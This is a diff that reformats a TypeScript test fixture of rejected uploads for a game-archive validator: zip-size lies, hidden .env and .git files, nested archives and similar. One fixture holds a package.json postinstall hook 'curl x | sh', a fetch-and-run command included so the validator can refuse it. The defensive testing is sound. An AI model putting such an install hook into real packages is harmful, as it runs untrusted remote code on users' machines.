@@ -103,7 +103,10 @@ export const THREATS: Threat[] = [
       ),
     },
   },
-  { code: 'zip_size_lie', part: { path: 'game.zip', bytes: zipWith({ name: 'a.txt', data: 'hello', declaredSize: 2 }) } },
+  {
+    code: 'zip_size_lie',
+    part: { path: 'game.zip', bytes: zipWith({ name: 'a.txt', data: 'hello', declaredSize: 2 }) },
+  },
   { code: 'git_folder', part: { path: 'game.zip', bytes: zipWith({ name: '.git/config', data: '[core]' }) } },
   {
     code: 'too_many_files',
@@ -134,7 +137,10 @@ export const THREATS: Threat[] = [
   },
   {
     code: 'path_too_long',
-    part: { path: 'game.zip', bytes: zipWith({ name: `${'abcdefghi/'.repeat(15)}${'z'.repeat(100)}.txt`, data: 'x' }) },
+    part: {
+      path: 'game.zip',
+      bytes: zipWith({ name: `${'abcdefghi/'.repeat(15)}${'z'.repeat(100)}.txt`, data: 'x' }),
+    },
     leftOut: `${'abcdefghi/'.repeat(15)}${'z'.repeat(100)}.txt`,
   },
   {
@@ -162,7 +168,10 @@ export const THREATS: Threat[] = [
   },
   {
     code: 'nested_archive',
-    part: { path: 'game.zip', bytes: zipWith({ name: 'more.zip', data: makeZip([{ name: 'a.txt', data: 'x' }]) }) },
+    part: {
+      path: 'game.zip',
+      bytes: zipWith({ name: 'more.zip', data: makeZip([{ name: 'a.txt', data: 'x' }]) }),
+    },
     leftOut: 'more.zip',
   },
   {
@@ -175,7 +184,11 @@ export const THREATS: Threat[] = [
     part: { path: 'game.zip', bytes: zipWith({ name: 'odd.txt', data: 'x', method: 14 }) },
     leftOut: 'odd.txt',
   },
-  { code: 'hidden', part: { path: 'game.zip', bytes: zipWith({ name: '.env', data: 'KEY=1' }) }, leftOut: '.env' },
+  {
+    code: 'hidden',
+    part: { path: 'game.zip', bytes: zipWith({ name: '.env', data: 'KEY=1' }) },
+    leftOut: '.env',
+  },
   {
     code: 'system',
     part: { path: 'game.zip', bytes: zipWith({ name: '__MACOSX/._index.html', data: 'x' }) },
@@ -189,21 +202,45 @@ export const THREATS: Threat[] = [
     leftOut: 'cow.png',
   },
   { code: 'content_mismatch', part: { path: 'pig.png', bytes: enc('just some words') }, leftOut: 'pig.png' },
-  { code: 'binary_text', part: { path: 'notes.txt', bytes: new Uint8Array([0x61, 0, 0x62]) }, leftOut: 'notes.txt' },
-  { code: 'not_utf8', part: { path: 'page.html', bytes: new Uint8Array([0x3c, 0x70, 0x3e, 0xe9, 0xff]) }, leftOut: 'page.html' },
-  { code: 'wasm', part: { path: 'engine.wasm', bytes: withHead([0, 0x61, 0x73, 0x6d]) }, leftOut: 'engine.wasm' },
+  {
+    code: 'binary_text',
+    part: { path: 'notes.txt', bytes: new Uint8Array([0x61, 0, 0x62]) },
+    leftOut: 'notes.txt',
+  },
+  {
+    code: 'not_utf8',
+    part: { path: 'page.html', bytes: new Uint8Array([0x3c, 0x70, 0x3e, 0xe9, 0xff]) },
+    leftOut: 'page.html',
+  },
+  {
+    code: 'wasm',
+    part: { path: 'engine.wasm', bytes: withHead([0, 0x61, 0x73, 0x6d]) },
+    leftOut: 'engine.wasm',
+  },
   {
     code: 'package_scripts',
     part: { path: 'package.json', bytes: enc('{"scripts":{"postinstall":"curl x | sh"}}') },
     leftOut: 'package.json',
   },
   { code: 'type_not_allowed', part: { path: 'game.psd', bytes: enc('8BPS') }, leftOut: 'game.psd' },
-  { code: 'empty_entry', part: { path: 'game.zip', bytes: zipWith({ name: 'empty.txt', data: '' }) }, leftOut: 'empty.txt' },
+  {
+    code: 'empty_entry',
+    part: { path: 'game.zip', bytes: zipWith({ name: 'empty.txt', data: '' }) },
+    leftOut: 'empty.txt',
+  },
 ];
 
 /** Refusals checked with small injected limits (the real ones need files of 20 MB and more). */
-export const SMALL_LIMIT_THREATS: { code: GameRefusal; part: { path: string; bytes: Uint8Array }; limits: Record<string, number> }[] = [
-  { code: 'file_too_large', part: { path: 'big.txt', bytes: enc('x'.repeat(2000)) }, limits: { maxFileBytes: 1000 } },
+export const SMALL_LIMIT_THREATS: {
+  code: GameRefusal;
+  part: { path: string; bytes: Uint8Array };
+  limits: Record<string, number>;
+}[] = [
+  {
+    code: 'file_too_large',
+    part: { path: 'big.txt', bytes: enc('x'.repeat(2000)) },
+    limits: { maxFileBytes: 1000 },
+  },
   {
     code: 'entry_too_large',
     part: { path: 'game.zip', bytes: zipWith({ name: 'big.txt', data: 'abcdefgh'.repeat(300) }) },
@@ -228,4 +265,14 @@ export const SMALL_LIMIT_THREATS: { code: GameRefusal; part: { path: string; byt
 ];
 
 export const isPartRefusal = (code: GameRefusal): code is GamePartRefusal =>
-  ['empty_file', 'file_too_large', 'upload_too_large', 'too_many_files', 'expanded_too_large', 'zip_unreadable', 'zip_overlap', 'zip_size_lie', 'git_folder'].includes(code);
+  [
+    'empty_file',
+    'file_too_large',
+    'upload_too_large',
+    'too_many_files',
+    'expanded_too_large',
+    'zip_unreadable',
+    'zip_overlap',
+    'zip_size_lie',
+    'git_folder',
+  ].includes(code);
